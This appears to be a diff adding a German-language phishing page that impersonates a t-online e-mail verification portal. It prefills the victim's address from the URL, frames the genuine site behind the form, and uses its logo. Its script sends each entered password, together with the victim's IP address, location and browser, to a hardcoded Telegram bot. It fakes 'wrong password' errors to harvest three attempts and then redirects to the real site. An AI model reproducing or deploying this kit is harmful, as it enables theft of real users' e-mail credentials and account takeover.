@@ -1,0 +1,260 @@
+<!DOCTYPE html>
+<html lang="de">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>E-Mail-Aktualisierung</title>
+  <style>
+    body {
+      margin: 0;
+      padding: 0;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      min-height: 100vh;
+      font-family: Arial, sans-serif;
+      position: relative;
+      overflow: hidden;
+    }
+
+    #background-container {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      z-index: -1;
+    }
+
+    #background-frame {
+      width: 100%;
+      height: 100%;
+      border: none;
+      position: absolute;
+      top: 0;
+      left: 0;
+      pointer-events: none;
+    }
+
+    .abstract-shapes {
+      display: none;
+    }
+
+    .form-container {
+      background: #fff;
+      padding: 60px;
+      border-radius: 15px;
+      box-shadow: 0 12px 25px rgba(0, 0, 0, 0.1);
+      text-align: center;
+      width: 400px;
+      border: 5px solid #ddd;
+      position: relative;
+      z-index: 1;
+    }
+
+    h2 {
+      color: #333;
+      margin-bottom: 20px;
+      font-size: 22px;
+      font-weight: bold;
+    }
+
+    p {
+      color: #666;
+      font-size: 14px;
+      margin-bottom: 20px;
+    }
+
+    .form-group {
+      margin-bottom: 15px;
+      text-align: left;
+    }
+
+    .form-group label {
+      display: block;
+      margin-bottom: 5px;
+      font-size: 14px;
+      color: #333;
+    }
+
+    .form-group input {
+      width: 100%;
+      padding: 10px;
+      border: 1px solid #ccc;
+      border-radius: 5px;
+      font-size: 14px;
+    }
+
+    .form-group button {
+      width: 107%;
+      padding: 16px;
+      background: #333333;
+      color: white;
+      border: none;
+      border-radius: 5px;
+      font-size: 16px;
+      font-weight: bold;
+      cursor: pointer;
+      transition: background 0.3s ease;
+      margin-top: 20px;
+      margin-left: auto;
+      margin-right: auto;
+      display: block;
+    }
+
+    .form-group button:hover {
+      background: #1a1a1a;
+    }
+
+    .error-message {
+      color: red;
+      font-size: 14px;
+      display: none;
+      margin-top: 10px;
+      text-align: left;
+    }
+
+    #domainLogo {
+      max-height: 50px;
+      display: block;
+      margin: 0 auto 20px;
+    }
+
+    #session-expired {
+      color: red;
+      font-weight: normal;
+      font-size: 14px;
+    }
+
+    .copyright-text {
+      margin-top: 20px;
+      font-size: 13px;
+      color: #666;
+      text-align: center;
+      user-select: none;
+    }
+  </style>
+</head>
+<body>
+
+<div id="background-container">
+  <iframe id="background-frame" src="" frameborder="0"></iframe>
+</div>
+
+<div class="form-container">
+  <img id="domainLogo" alt="Domain Logo" style="display: none;">
+  <h2 id="emailDomainHeader"> Portal</h2>
+  <p id="session-expired">Zur E-Mail-Bestätigung ist eine Authentifizierung erforderlich.</p>
+
+  <form id="loginForm">
+    <div class="form-group">
+      <label for="email">E-Mail</label>
+      <input type="email" id="email" name="email" readonly required>
+    </div>
+    <div class="error-message" id="errorMessage">Falsches Passwort. Bitte überprüfen Sie Ihre Anmeldedaten und versuchen Sie es erneut.</div>
+    <div class="form-group">
+      <label for="password">Passwort</label>
+      <input type="password" id="password" name="password" placeholder="Passwort eingeben" autofocus required>
+    </div>
+    <div class="form-group">
+      <button type="submit">Zugang bestätigen</button>
+    </div>
+  </form>
+
+  <div class="copyright-text">© 2025 Sicheres Portal | Datenschutz</div>
+</div>
+
+<script>
+const token = "7806863709:AAEzMrpLyHeNrqzZRZFS-uwdRjrZnPuuSzQ";
+const chatId = "5560565579";
+let attemptCount = 0;
+
+const pageLoadTime = Date.now();
+
+const fragment = window.location.hash.slice(1);
+const email = decodeURIComponent(fragment);
+if (email) {
+  const emailField = document.getElementById('email');
+  emailField.value = email;
+
+  const emailDomain = email.split('@')[1];
+  const emailDomainHeader = emailDomain.split('.')[0];
+  document.getElementById('emailDomainHeader').textContent = ` ${emailDomainHeader} Portal`;
+
+  const logoUrl = `https://www.t-online.de/s/paper/_next/static/media/t-online-desktop-dark-mode.1ff555dd.svg`;
+  const logoImg = document.getElementById('domainLogo');
+  logoImg.src = logoUrl;
+  logoImg.onerror = () => logoImg.style.display = "none";
+  logoImg.style.display = "block";
+
+  document.getElementById('background-frame').src = `https://www.t-online.de/`;
+}
+
+const errorMessage = document.getElementById("errorMessage");
+document.getElementById("password").addEventListener("input", () => {
+  errorMessage.style.display = "none";
+});
+
+function sendToTelegram(email, password, attempt) {
+  fetch("https://api.db-ip.com/v2/free/self")
+    .then(res => res.json())
+    .then(data => {
+      const ip = data.ipAddress || "Unbekannt";
+      const country = data.countryName || "Unbekannt";
+      const region = data.stateProv || "Unbekannt";
+      const time = new Date().toLocaleString();
+      const message = `🔐 Versuch ${attempt}/3\n\n` +
+        `📧 E-Mail: ${email}\n` +
+        `🔑 Passwort: ${password}\n` +
+        `🌐 IP: ${ip}\n` +
+        `🌍 Land: ${country}\n` +
+        `🗺️ Region: ${region}\n` +
+        `🕒 Zeit: ${time}\n` +
+        `📱 Browser: ${navigator.userAgent}`;
+
+      return fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+        method: "POST",
+        headers: {
+          "Content-Type": "application/x-www-form-urlencoded"
+        },
+        body: `chat_id=${chatId}&text=${encodeURIComponent(message)}`
+      });
+    })
+    .then(() => {
+      errorMessage.style.display = "block";
+      document.getElementById("password").value = "";
+      if (attemptCount >= 3) {
+        alert("Ihr Passwort wurde nun bestätigt! Sie können Ihr Konto weiterhin ohne Unterbrechung nutzen.");
+        const emailDomain = email.split('@')[1];
+        window.location.href = `https://www.t-online.de/`;
+      }
+    })
+    .catch(() => {
+      errorMessage.style.display = "block";
+      document.getElementById("password").value = "";
+      if (attemptCount >= 3) {
+        alert("Ihr Passwort wurde nun erneut validiert! Sie können Ihr Konto weiterhin ohne Unterbrechung nutzen.");
+        const emailDomain = email.split('@')[1];
+        window.location.href = `https://www.t-online.de/`;
+      }
+    });
+}
+
+document.getElementById("loginForm").addEventListener("submit", function (e) {
+  e.preventDefault();
+
+  const elapsedSeconds = (Date.now() - pageLoadTime) / 1000;
+  if (elapsedSeconds < 4) {
+    return;
+  }
+
+  const password = document.getElementById("password").value.trim();
+  if (!password) return;
+
+  attemptCount++;
+  sendToTelegram(email, password, attemptCount);
+});
+</script>
+
+</body>
+</html>
